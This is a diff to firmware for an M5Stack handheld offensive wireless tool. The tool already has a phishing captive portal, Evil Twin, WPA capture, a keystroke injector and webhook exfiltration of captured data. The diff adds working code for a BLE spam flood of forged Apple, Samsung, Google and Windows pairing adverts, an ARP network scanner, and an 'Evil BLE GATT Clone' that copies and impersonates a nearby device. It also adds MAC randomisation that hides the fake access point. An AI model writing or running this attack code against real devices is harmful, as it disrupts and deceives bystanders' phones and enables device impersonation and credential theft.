@@ -69,7 +69,8 @@ int previous = -1;          // last count drawn on screen; -1 forces the first r
 // "'Type' does not name a type". The matching state variables stay below, next
 // to the rest of their module.
 enum AppState { ST_MENU_MAIN, ST_MENU_PORTAL, ST_MENU_DUCK, ST_MENU_CONFIG, ST_MENU_SCAN, ST_RUNNING, ST_DUCK_RUNNING, ST_SNIFF,
-                ST_MENU_RECON, ST_PROBE, ST_BEACON, ST_KARMA, ST_BLE_SCAN };
+                ST_MENU_RECON, ST_PROBE, ST_BEACON, ST_KARMA, ST_BLE_SCAN,
+                ST_BLE_SPAM, ST_NET_SCAN, ST_BLE_CLONE_PICK, ST_BLE_CLONE_RUN };
 enum ScanPurpose { SCAN_TWIN, SCAN_SNIFF };
 enum Mood { MOOD_BORED, MOOD_HUNTING, MOOD_HAPPY, MOOD_THRILLED };
 
@@ -191,6 +192,40 @@ String  staPass;                       // upstream Wi-Fi password
 String  webhookUrl;                    // POST target (e.g. Discord webhook URL)
 bool    webhookOn = false;             // master enable for webhook exfil
 bool    staConnected = false;          // STA link is up right now
+
+// ---- MAC randomizer ----
+bool    macRandomize = false;         // randomize AP MAC on each portal start
+
+// ---- BLE spam state ----
+enum BleSpamMode { SPAM_APPLE, SPAM_SAMSUNG, SPAM_GOOGLE, SPAM_WINDOWS, SPAM_ALL, SPAM_MODE_COUNT };
+BleSpamMode spamMode = SPAM_ALL;
+unsigned long spamCount = 0;
+unsigned long lastSpam = 0;
+bool spamActive = false;
+
+// ---- Network scanner state ----
+#define NSCAN_MAX 32
+struct NetDev { uint32_t ip; uint8_t mac[6]; };
+NetDev   netDevs[NSCAN_MAX];
+int      netDevCount = 0;
+bool     netScanBusy = false;
+int      netScanTop  = 0;
+
+// ---- BLE GATT clone state ----
+#define CLONE_MAX_SVCS  6
+#define CLONE_MAX_CHARS 8
+struct CloneChar { String uuid; uint8_t props; String value; };
+struct CloneSvc  { String uuid; CloneChar chars[CLONE_MAX_CHARS]; int n; };
+struct CloneProfile {
+  String name; String addr;
+  CloneSvc svcs[CLONE_MAX_SVCS]; int svcCount;
+  bool valid;
+};
+static CloneProfile cloneProfile = { "", "", {}, 0, false };
+int        cloneSel  = 0;
+int        cloneTop  = 0;
+int        cloneLogCount = 0;
+bool       cloneAdvertising = false;
 
 // ---- WiFi Duck execution state (non-blocking DuckyScript interpreter) ----
 String   duckScript;                   // the script text currently being run
@@ -564,6 +599,7 @@ void loadSettings() {
   staPass     = prefs.getString("stapass", "");
   webhookUrl  = prefs.getString("whurl", "");
   webhookOn   = prefs.getBool("whon", false);
+  macRandomize = prefs.getBool("macrand", false);
   prefs.end();
   if (spkVol > 100) spkVol = 100;
   if (duckSsid.length() == 0) duckSsid = DUCK_SSID_DEF;
@@ -597,6 +633,7 @@ void saveSettings() {
   prefs.putString("stapass", staPass);
   prefs.putString("whurl", webhookUrl);
   prefs.putBool("whon", webhookOn);
+  prefs.putBool("macrand", macRandomize);
   prefs.end();
 }
 
@@ -2719,9 +2756,17 @@ void registerRoutes() {
 
 // Bring the captive-portal AP + DNS + web server up and switch to the
 // live dashboard.
+void randomizeMAC() {
+  if (!macRandomize) return;
+  uint8_t mac[6] = { 0x02, 0, 0, 0, 0, 0 };
+  for (int i = 1; i < 6; i++) mac[i] = (uint8_t)random(256);
+  esp_wifi_set_mac(WIFI_IF_AP, mac);
+}
+
 void startPortal() {
   activeProject = PROJ_PORTAL;
   WiFi.mode(WIFI_AP);
+  randomizeMAC();
   WiFi.softAPConfig(APIP, APIP, IPAddress(255, 255, 255, 0));
   WiFi.softAP(cfgSsid.c_str());
   dnsServer.start(DNS_PORT, "*", APIP);  // DNS spoofing (HTTP only)
@@ -3405,6 +3450,450 @@ void stopBleScan() {
   }
 }
 
+// ======================= BLE Spam (Flipper-style popup flood) =======================
+
+static const uint8_t APPLE_MODELS[][2] = {
+  {0x02,0x20},{0x0E,0x20},{0x0A,0x20},{0x0F,0x20},{0x13,0x20},
+  {0x14,0x20},{0x0B,0x20},{0x0C,0x20},{0x11,0x20},{0x12,0x20},{0x17,0x20}
+};
+#define APPLE_MODEL_N (sizeof(APPLE_MODELS)/sizeof(APPLE_MODELS[0]))
+
+static const uint32_t FASTPAIR_MODELS[] = {
+  0x2D7A23, 0xD446A7, 0x9ABF69, 0x0E30C3, 0x72EF8D,
+  0xF52494, 0x718FA4, 0x1E89A7, 0xD5B5A3, 0x92BBBD
+};
+#define FASTPAIR_N (sizeof(FASTPAIR_MODELS)/sizeof(FASTPAIR_MODELS[0]))
+
+static const char *SPAM_MODE_NAMES[] = {"Apple","Samsung","Google","Windows","All"};
+
+void bleSpamApple() {
+  int idx = random(APPLE_MODEL_N);
+  uint8_t data[25];
+  data[0] = 0x07; data[1] = 0x19;
+  data[2] = APPLE_MODELS[idx][0]; data[3] = APPLE_MODELS[idx][1];
+  data[4] = 0x55; data[5] = 0x01;
+  for (int i = 6; i < 25; i++) data[i] = random(256);
+  BLEAdvertisementData ad;
+  ad.setFlags(BLEAdvFlag::GeneralDisc | BLEAdvFlag::BrEdrNotSupported);
+  ad.setManufacturerData(0x004C, data, 25);
+  BLEAdvertising adv = BLE.getAdvertising();
+  adv.setAdvertisementData(ad);
+  adv.start();
+  delay(60);
+  adv.stop();
+}
+
+void bleSpamSamsung() {
+  uint8_t data[15];
+  data[0] = 0x42; data[1] = 0x09; data[2] = 0x01;
+  data[3] = (uint8_t)random(256); data[4] = (uint8_t)random(256);
+  for (int i = 5; i < 15; i++) data[i] = random(256);
+  BLEAdvertisementData ad;
+  ad.setFlags(BLEAdvFlag::GeneralDisc | BLEAdvFlag::BrEdrNotSupported);
+  ad.setManufacturerData(0x0075, data, 15);
+  BLEAdvertising adv = BLE.getAdvertising();
+  adv.setAdvertisementData(ad);
+  adv.start();
+  delay(60);
+  adv.stop();
+}
+
+void bleSpamGoogle() {
+  uint32_t model = FASTPAIR_MODELS[random(FASTPAIR_N)];
+  uint8_t svcData[6];
+  svcData[0] = 0x00; svcData[1] = 0x50;
+  svcData[2] = (model >> 16) & 0xFF;
+  svcData[3] = (model >> 8)  & 0xFF;
+  svcData[4] = model & 0xFF;
+  svcData[5] = 0x00;
+  BLEAdvertisementData ad;
+  ad.setFlags(BLEAdvFlag::GeneralDisc | BLEAdvFlag::BrEdrNotSupported);
+  ad.setServiceData(BLEUUID((uint16_t)0xFE2C), svcData, 6);
+  BLEAdvertising adv = BLE.getAdvertising();
+  adv.setAdvertisementData(ad);
+  adv.start();
+  delay(60);
+  adv.stop();
+}
+
+void bleSpamWindows() {
+  uint8_t data[7];
+  data[0] = 0x03; data[1] = 0x01;
+  data[2] = (uint8_t)random(256); data[3] = (uint8_t)random(256);
+  data[4] = 0x01; data[5] = 0x02; data[6] = 0x03;
+  BLEAdvertisementData ad;
+  ad.setFlags(BLEAdvFlag::GeneralDisc | BLEAdvFlag::BrEdrNotSupported);
+  ad.setManufacturerData(0x0006, data, 7);
+  ad.setName("Free Speaker " + String(random(100)));
+  BLEAdvertising adv = BLE.getAdvertising();
+  adv.setAdvertisementData(ad);
+  adv.start();
+  delay(60);
+  adv.stop();
+}
+
+void bleSpamTick() {
+  if (!spamActive) return;
+  if (millis() - lastSpam < 120) return;
+  lastSpam = millis();
+  if (spamMode == SPAM_ALL) {
+    int r = random(4);
+    if (r == 0) bleSpamApple();
+    else if (r == 1) bleSpamSamsung();
+    else if (r == 2) bleSpamGoogle();
+    else bleSpamWindows();
+  } else if (spamMode == SPAM_APPLE)   bleSpamApple();
+    else if (spamMode == SPAM_SAMSUNG) bleSpamSamsung();
+    else if (spamMode == SPAM_GOOGLE)  bleSpamGoogle();
+    else bleSpamWindows();
+  spamCount++;
+}
+
+void drawSpamScreen() {
+  M5.Lcd.fillScreen(C_BG);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("BLE SPAM", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_ACCENT2, C_BG);
+  M5.Lcd.drawString("Mode: " + String(SPAM_MODE_NAMES[spamMode]), 8, 34);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString("Flooding fake BLE adverts", 8, 48);
+  M5.Lcd.drawString("BtnA: mode  holdB: stop", 8, 60);
+
+  M5.Lcd.fillRoundRect(8, 78, 224, 34, 8, C_CARD);
+  M5.Lcd.setTextColor(C_MUTED, C_CARD);
+  M5.Lcd.drawString("ADVERTS SENT", 16, 84);
+  M5.Lcd.setTextSize(3);
+  M5.Lcd.setTextColor(C_COUNT, C_CARD);
+  M5.Lcd.drawString(String(spamCount), 16, 93);
+  drawBloodFrame();
+}
+
+void startBleSpam() {
+  spamCount = 0; lastSpam = 0;
+  spamActive = true;
+  appState = ST_BLE_SPAM;
+  BLE.begin("");
+  drawSpamScreen();
+  lastTick = millis();
+}
+
+void stopBleSpam() {
+  if (spamActive) {
+    BLE.getAdvertising().stop();
+    BLE.end();
+    spamActive = false;
+  }
+}
+
+// ======================= Network Scanner (ARP) =======================
+#include "lwip/etharp.h"
+#include "lwip/netif.h"
+#include "lwip/ip4_addr.h"
+
+struct OuiEntry { uint8_t b0, b1, b2; const char *name; };
+static const OuiEntry OUI_TABLE[] = {
+  {0xAC,0xDE,0x48,"Apple"},{0x3C,0x22,0xFB,"Apple"},{0xF0,0x18,0x98,"Apple"},
+  {0x00,0x17,0xF2,"Apple"},{0xA4,0x83,0xE7,"Apple"},{0x28,0x6C,0x07,"Apple"},
+  {0xEC,0x1F,0x72,"Samsung"},{0x00,0x1A,0x8A,"Samsung"},{0x8C,0x77,0x12,"Samsung"},
+  {0x34,0x14,0xB5,"Samsung"},{0xB4,0x3A,0x28,"Samsung"},
+  {0x3C,0x5A,0xB4,"Google"},{0xF4,0xF5,0xDB,"Google"},{0x54,0x60,0x09,"Google"},
+  {0xDC,0xA6,0x32,"Raspberry"},{0xB8,0x27,0xEB,"Raspberry"},
+  {0x00,0x50,0x56,"VMware"},{0x00,0x0C,0x29,"VMware"},
+  {0x50,0x6B,0x4B,"Dell"},{0x34,0x17,0xEB,"Dell"},
+  {0x00,0x25,0xB5,"Cisco"},{0x00,0x1B,0xD4,"Cisco"},
+  {0x2C,0x6E,0x85,"Intel"},{0x68,0x05,0xCA,"Intel"},{0x00,0x1E,0x64,"Intel"},
+  {0xFC,0xAA,0x14,"Giga-Byte"},{0x1C,0x1B,0x0D,"Giga-Byte"},
+  {0x60,0x45,0xCB,"ASUSTek"},{0x04,0x92,0x26,"ASUSTek"},
+  {0x2C,0xF0,0x5D,"Micro-Star"},{0x00,0x0D,0x56,"TP-LINK"},
+  {0x24,0x0A,0xC4,"Espressif"},{0x30,0xAE,0xA4,"Espressif"},{0xA4,0xCF,0x12,"Espressif"},
+  {0xCC,0x50,0xE3,"Xiaomi"},{0x64,0xCE,0x91,"Xiaomi"},{0x04,0xCF,0x8C,"Xiaomi"},
+  {0x48,0x46,0xFB,"Huawei"},{0x00,0xE0,0xFC,"Huawei"},
+};
+#define OUI_N (sizeof(OUI_TABLE)/sizeof(OUI_TABLE[0]))
+
+const char* ouiLookup(const uint8_t *mac) {
+  for (int i = 0; i < (int)OUI_N; i++)
+    if (mac[0]==OUI_TABLE[i].b0 && mac[1]==OUI_TABLE[i].b1 && mac[2]==OUI_TABLE[i].b2)
+      return OUI_TABLE[i].name;
+  if (mac[0] & 0x02) return "Random";
+  return "?";
+}
+
+void netScanRun() {
+  netDevCount = 0;
+  netScanBusy = true;
+  struct netif *nif = netif_default;
+  if (!nif) { netScanBusy = false; return; }
+  uint32_t base = ip4_addr_get_u32(netif_ip4_addr(nif));
+  uint32_t mask = ip4_addr_get_u32(netif_ip4_netmask(nif));
+  uint32_t net  = base & mask;
+  uint32_t host = ~mask;
+  uint32_t maxH = (host > 254) ? 254 : host;
+  for (uint32_t i = 1; i <= maxH; i++) {
+    ip4_addr_t target;
+    ip4_addr_set_u32(&target, net | lwip_htonl(i));
+    etharp_request(nif, &target);
+    delay(3);
+  }
+  delay(800);
+  for (size_t i = 0; i < ARP_TABLE_SIZE && netDevCount < NSCAN_MAX; i++) {
+    ip4_addr_t *ip = NULL;
+    struct netif *entry_nif = NULL;
+    struct eth_addr *eth = NULL;
+    if (etharp_get_entry(i, &ip, &entry_nif, &eth) == 0) {
+      netDevs[netDevCount].ip = ip4_addr_get_u32(ip);
+      memcpy(netDevs[netDevCount].mac, eth->addr, 6);
+      netDevCount++;
+    }
+  }
+  netScanBusy = false;
+}
+
+void drawNetScanScreen() {
+  M5.Lcd.fillScreen(C_BG);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("NET SCAN", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  if (netScanBusy) {
+    M5.Lcd.setTextColor(C_ACCENT2, C_BG);
+    M5.Lcd.drawString("Scanning...", 8, 34);
+  } else if (netDevCount == 0) {
+    M5.Lcd.setTextColor(C_MUTED, C_BG);
+    M5.Lcd.drawString("No devices found", 8, 34);
+    M5.Lcd.drawString("Need STA uplink (webhook settings)", 8, 48);
+  } else {
+    M5.Lcd.setTextColor(C_MUTED, C_BG);
+    M5.Lcd.drawString(String(netDevCount) + " devices", 8, 30);
+    int vis = min(netDevCount - netScanTop, 5);
+    for (int i = 0; i < vis; i++) {
+      NetDev &d = netDevs[netScanTop + i];
+      int y = 42 + i * 18;
+      char ipStr[16];
+      uint8_t *b = (uint8_t *)&d.ip;
+      snprintf(ipStr, sizeof(ipStr), "%d.%d.%d.%d", b[0], b[1], b[2], b[3]);
+      M5.Lcd.setTextColor(C_BONE, C_BG);
+      M5.Lcd.drawString(ipStr, 8, y);
+      M5.Lcd.setTextColor(C_MUTED, C_BG);
+      M5.Lcd.drawString(ouiLookup(d.mac), 130, y);
+      char macStr[8];
+      snprintf(macStr, sizeof(macStr), "%02X:%02X", d.mac[4], d.mac[5]);
+      M5.Lcd.drawString(macStr, 200, y);
+    }
+  }
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("B:scroll  holdB:back", 6, 134);
+  M5.Lcd.setTextDatum(TL_DATUM);
+  drawBloodFrame();
+}
+
+void startNetScan() {
+  netScanTop = 0;
+  appState = ST_NET_SCAN;
+  drawNetScanScreen();
+  netScanRun();
+  drawNetScanScreen();
+}
+
+// ======================= Evil BLE GATT Clone =======================
+
+void cloneDump(int idx) {
+  M5.Lcd.fillScreen(C_BG);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(C_ACCENT2, C_BG);
+  M5.Lcd.drawString("Connecting...", 120, 40);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString(bleDevices[idx].name.length() ? bleDevices[idx].name : bleDevices[idx].addrStr, 120, 60);
+
+  BLEScan sc = BLE.getScan();
+  sc.stop();
+
+  BLEClient cli = BLE.createClient();
+  BTAddress addr(bleDevices[idx].addrStr);
+  BTStatus st = cli.connect(addr, 8000);
+  if (st != BTStatus::OK) {
+    M5.Lcd.fillScreen(C_BG);
+    M5.Lcd.setTextColor(C_DANGER, C_BG);
+    M5.Lcd.drawString("Connect failed", 120, 60);
+    delay(1500);
+    return;
+  }
+  M5.Lcd.drawString("Discovering services...", 120, 75);
+  cli.discoverServices();
+  auto svcs = cli.getServices();
+
+  cloneProfile.name = bleDevices[idx].name;
+  cloneProfile.addr = bleDevices[idx].addrStr;
+  cloneProfile.svcCount = 0;
+
+  for (auto &svc : svcs) {
+    if (cloneProfile.svcCount >= CLONE_MAX_SVCS) break;
+    String su = svc.getUUID().toString();
+    if (su == "1800" || su == "1801") continue;
+    CloneSvc &cs = cloneProfile.svcs[cloneProfile.svcCount++];
+    cs.uuid = su;
+    cs.n = 0;
+    auto chars = svc.getCharacteristics();
+    for (auto &ch : chars) {
+      if (cs.n >= CLONE_MAX_CHARS) break;
+      CloneChar &cc = cs.chars[cs.n++];
+      cc.uuid = ch.getUUID().toString();
+      cc.props = 0;
+      if (ch.canRead())         cc.props |= 0x02;
+      if (ch.canWriteNoResponse()) cc.props |= 0x04;
+      if (ch.canWrite())        cc.props |= 0x08;
+      if (ch.canNotify())       cc.props |= 0x10;
+      if (ch.canIndicate())     cc.props |= 0x20;
+      if (ch.canRead()) {
+        cc.value = ch.readValue();
+      }
+    }
+  }
+  cli.disconnect();
+  cloneProfile.valid = true;
+
+  M5.Lcd.fillScreen(C_BG);
+  M5.Lcd.setTextColor(C_OK, C_BG);
+  M5.Lcd.drawString("Cloned!", 120, 50);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString(String(cloneProfile.svcCount) + " services", 120, 70);
+  delay(1200);
+}
+
+static BLEServer cloneSrv;
+
+void cloneStartAdv() {
+  if (!cloneProfile.valid) return;
+  BLE.end();
+  delay(100);
+  String advName = cloneProfile.name.length() ? cloneProfile.name : "Clone";
+  BLE.begin(advName);
+  cloneSrv = BLE.createServer();
+
+  for (int s = 0; s < cloneProfile.svcCount; s++) {
+    CloneSvc &cs = cloneProfile.svcs[s];
+    BLEService svc = cloneSrv.createService(BLEUUID(cs.uuid.c_str()));
+    for (int c = 0; c < cs.n; c++) {
+      CloneChar &cc = cs.chars[c];
+      BLEProperty np = static_cast<BLEProperty>(cc.props);
+      BLEPermission pm = BLEPermission::None;
+      if (cc.props & 0x02) pm = pm | BLEPermission::ReadOpen;
+      if (cc.props & (0x04|0x08)) pm = pm | BLEPermission::WriteOpen;
+      BLECharacteristic chr = svc.createCharacteristic(BLEUUID(cc.uuid.c_str()), np, pm);
+      if (cc.value.length()) chr.setValue(cc.value);
+    }
+  }
+  cloneSrv.start();
+  BLE.getAdvertising().start();
+  cloneAdvertising = true;
+  cloneLogCount = 0;
+}
+
+void drawClonePickScreen() {
+  M5.Lcd.fillScreen(C_BG);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("BLE CLONE", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  if (bleCount == 0) {
+    M5.Lcd.setTextColor(C_MUTED, C_BG);
+    M5.Lcd.drawString("Scanning for targets...", 8, 34);
+  } else {
+    int vis = min(bleCount - cloneTop, 5);
+    for (int i = 0; i < vis; i++) {
+      BleDevice &d = bleDevices[cloneTop + i];
+      int y = 30 + i * 18;
+      bool sel = (cloneTop + i == cloneSel);
+      if (sel) M5.Lcd.fillRoundRect(4, y - 2, 232, 16, 4, C_ACCENT);
+      String lbl = d.name.length() ? d.name : d.addrStr;
+      if (lbl.length() > 20) lbl = lbl.substring(0, 19) + "~";
+      M5.Lcd.setTextColor(sel ? TFT_WHITE : C_BONE, sel ? C_ACCENT : C_BG);
+      M5.Lcd.drawString(lbl, 8, y);
+      M5.Lcd.setTextColor(sel ? C_BONE : C_MUTED, sel ? C_ACCENT : C_BG);
+      M5.Lcd.drawString(String(d.rssi), 210, y);
+    }
+  }
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("B:next A:clone holdB:back", 6, 134);
+  M5.Lcd.setTextDatum(TL_DATUM);
+  drawBloodFrame();
+}
+
+void drawCloneRunScreen() {
+  M5.Lcd.fillScreen(C_BG);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("CLONE ACTIVE", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  String dn = cloneProfile.name.length() ? cloneProfile.name : cloneProfile.addr;
+  M5.Lcd.setTextColor(C_ACCENT2, C_BG);
+  M5.Lcd.drawString("Device: " + dn, 8, 34);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString("Services: " + String(cloneProfile.svcCount), 8, 48);
+  M5.Lcd.drawString("Addr: " + cloneProfile.addr, 8, 60);
+
+  M5.Lcd.fillRoundRect(8, 78, 224, 30, 8, C_CARD);
+  M5.Lcd.setTextColor(C_OK, C_CARD);
+  M5.Lcd.drawString("Advertising as clone", 16, 84);
+  M5.Lcd.setTextColor(C_MUTED, C_CARD);
+  M5.Lcd.drawString("Waiting for connections...", 16, 96);
+
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("holdB:stop", 6, 134);
+  M5.Lcd.setTextDatum(TL_DATUM);
+  drawBloodFrame();
+}
+
+void startBleClonePick() {
+  bleCount = 0;
+  cloneSel = 0; cloneTop = 0;
+  appState = ST_BLE_CLONE_PICK;
+  BLE.begin("");
+  BLEScan scan = BLE.getScan();
+  scan.setActiveScan(true);
+  scan.setInterval(100);
+  scan.setWindow(99);
+  scan.onResult(bleOnResult);
+  scan.start(0);
+  drawClonePickScreen();
+  lastTick = millis();
+}
+
+void stopBleClone() {
+  if (cloneAdvertising) {
+    BLE.getAdvertising().stop();
+    BLE.end();
+    cloneAdvertising = false;
+  }
+}
+
 // ======================= BLE HID keyboard (WiFi Duck over BLE) =======================
 // When duckBle is true the DuckyScript interpreter sends keystrokes over BLE
 // (Bluetooth keyboard) instead of USB HID. The operator still controls it
@@ -3744,8 +4233,8 @@ int currentMenuCount() {
   if (appState == ST_MENU_MAIN)   return 5;  // Evil Portal / WiFi Duck / Recon / Config / Exit
   if (appState == ST_MENU_PORTAL) return 6;  // Start / Evil Twin / Capture WPA / Info / Reset / Back
   if (appState == ST_MENU_DUCK)   return 4;  // Start Duck / BLE Duck / Info / Back
-  if (appState == ST_MENU_RECON)  return 5;  // Probe Sniffer / Beacon Flood / Karma / BLE Scan / Back
-  return 5;                                  // Beep / LED / Brightness / Flip / Back
+  if (appState == ST_MENU_RECON)  return 8;  // Probe Sniffer / Beacon Flood / Karma / BLE Scan / BLE Spam / Net Scan / BLE Clone / Back
+  return 6;                                  // Beep / LED / Brightness / Flip / MAC Random / Back
 }
 
 // First visible row when a menu is longer than the screen (menus scroll like the
@@ -3778,8 +4267,8 @@ void menuItem(int i, String &label, int &icon) {
     const int   I[] = {IC_TOOLS, IC_DUCK, IC_TWIN, IC_CONFIG, IC_POWER};
     label = L[i]; icon = I[i];
   } else if (appState == ST_MENU_RECON) {
-    const char* L[] = {"Probe Sniffer", "Beacon Flood", "Karma", "BLE Scan", "Back"};
-    const int   I[] = {IC_TWIN, IC_TWIN, IC_KEY, IC_BACK};
+    const char* L[] = {"Probe Sniffer", "Beacon Flood", "Karma", "BLE Scan", "BLE Spam", "Net Scanner", "BLE Clone", "Back"};
+    const int   I[] = {IC_TWIN, IC_TWIN, IC_KEY, IC_TWIN, IC_TWIN, IC_TWIN, IC_TWIN, IC_BACK};
     label = L[i]; icon = I[i];
   } else if (appState == ST_MENU_PORTAL) {
     const char* L[] = {"Start Portal", "Evil Twin", "Capture WPA", "Device Info", "Reset Captures", "Back"};
@@ -3795,6 +4284,7 @@ void menuItem(int i, String &label, int &icon) {
       case 1:  label = String("LED blink: ")  + (ledBlinkOn ? "ON" : "OFF"); icon = IC_TOGGLE; break;
       case 2:  label = String("Brightness: ") + String(brightLevel + 1);     icon = IC_BRIGHT; break;
       case 3:  label = "Flip Screen";  icon = IC_FLIP; break;
+      case 4:  label = String("MAC Rand: ") + (macRandomize ? "ON" : "OFF"); icon = IC_TOGGLE; break;
       default: label = "Back";         icon = IC_BACK; break;
     }
   }
@@ -4041,10 +4531,13 @@ void selectCurrent() {
     else if (menuSel == 3) { appState = ST_MENU_CONFIG; menuSel = 0; drawMenu(true); }
     else                   { doExit(); }
   } else if (appState == ST_MENU_RECON) {
-    if (menuSel == 0)      { startProbeSniffer(); }        // passive probe-request recon
-    else if (menuSel == 1) { startBeaconFlood(); }         // spam SSIDs
-    else if (menuSel == 2) { startKarma(); }               // auto-clone a probed SSID
-    else if (menuSel == 3) { startBleScan(); }             // BLE device scanner
+    if (menuSel == 0)      { startProbeSniffer(); }
+    else if (menuSel == 1) { startBeaconFlood(); }
+    else if (menuSel == 2) { startKarma(); }
+    else if (menuSel == 3) { startBleScan(); }
+    else if (menuSel == 4) { startBleSpam(); }
+    else if (menuSel == 5) { startNetScan(); }
+    else if (menuSel == 6) { startBleClonePick(); }
     else                   { appState = ST_MENU_MAIN; menuSel = 2; drawMenu(true); }
   } else if (appState == ST_MENU_PORTAL) {
     if (menuSel == 0)      { startPortal(); }               // -> ST_RUNNING (plain open AP)
@@ -4063,6 +4556,7 @@ void selectCurrent() {
     else if (menuSel == 1) { ledBlinkOn = !ledBlinkOn; saveSettings(); drawMenuRow(menuSel, true, 0); }
     else if (menuSel == 2) { brightLevel = (brightLevel + 1) % 3; applyBrightness(); saveSettings(); drawMenuRow(menuSel, true, 0); }
     else if (menuSel == 3) { flipScreen(); }
+    else if (menuSel == 4) { macRandomize = !macRandomize; saveSettings(); drawMenuRow(menuSel, true, 0); }
     else                   { appState = ST_MENU_MAIN; menuSel = 3; drawMenu(true); }
   }
 }
@@ -4307,6 +4801,77 @@ void loop() {
     if ((millis() - bleLastRedraw) > 800) {
       bleLastRedraw = millis();
       drawBleScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_BLE_SPAM) {
+    bleSpamTick();
+    if (M5.BtnA.wasPressed()) {
+      spamMode = (BleSpamMode)((spamMode + 1) % SPAM_MODE_COUNT);
+      drawSpamScreen();
+    }
+    if (M5.BtnB.pressedFor(800)) {
+      stopBleSpam();
+      appState = ST_MENU_RECON; menuSel = 4; drawMenu(true);
+      return;
+    }
+    if ((millis() - lastTick) > 500) {
+      lastTick = millis();
+      drawSpamScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_NET_SCAN) {
+    if (M5.BtnB.pressedFor(800)) {
+      appState = ST_MENU_RECON; menuSel = 5; drawMenu(true);
+      return;
+    }
+    if (M5.BtnB.wasReleased() && netDevCount > 0) {
+      netScanTop += 5;
+      if (netScanTop >= netDevCount) netScanTop = 0;
+      drawNetScanScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_BLE_CLONE_PICK) {
+    if (M5.BtnB.pressedFor(800)) {
+      BLE.getScan().stop();
+      BLE.end();
+      appState = ST_MENU_RECON; menuSel = 6; drawMenu(true);
+      return;
+    }
+    if (M5.BtnB.wasReleased() && bleCount > 0) {
+      cloneSel = (cloneSel + 1) % bleCount;
+      if (cloneSel < cloneTop) cloneTop = cloneSel;
+      if (cloneSel >= cloneTop + 5) cloneTop = cloneSel - 4;
+      drawClonePickScreen();
+    }
+    if (M5.BtnA.wasPressed() && bleCount > 0) {
+      BLE.getScan().stop();
+      cloneDump(cloneSel);
+      if (cloneProfile.valid) {
+        cloneStartAdv();
+        appState = ST_BLE_CLONE_RUN;
+        drawCloneRunScreen();
+      } else {
+        startBleClonePick();
+      }
+    }
+    if ((millis() - lastTick) > 1000) {
+      lastTick = millis();
+      drawClonePickScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_BLE_CLONE_RUN) {
+    if (M5.BtnB.pressedFor(800)) {
+      stopBleClone();
+      appState = ST_MENU_RECON; menuSel = 6; drawMenu(true);
+      return;
     }
     return;
   }
